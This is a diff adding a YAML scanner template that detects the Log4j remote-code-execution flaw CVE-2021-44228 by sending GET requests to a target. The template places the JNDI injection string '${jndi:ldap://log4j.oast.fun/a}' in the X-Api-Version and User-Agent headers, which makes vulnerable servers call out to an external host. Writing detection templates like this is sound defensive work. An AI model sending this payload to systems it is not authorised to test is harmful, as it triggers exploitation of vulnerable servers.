@@ -1,0 +1,25 @@
+id: qaher-log4j-detection
+name: Log4Shell Detection
+description: Detects Apache Log4j RCE (CVE-2021-44228) via JNDI LDAP lookup in headers
+author: Ahmed Ayman Fikry
+severity: critical
+category: web
+tags:
+  - log4j
+  - rce
+  - cve-2021-44228
+metadata:
+  cve: CVE-2021-44228
+  cvss: "10.0"
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}"
+    headers:
+      X-Api-Version: "${jndi:ldap://log4j.oast.fun/a}"
+      User-Agent: "${jndi:ldap://log4j.oast.fun/a}"
+    matchers:
+      - type: word
+        words:
+          - "oast"
+        part: body
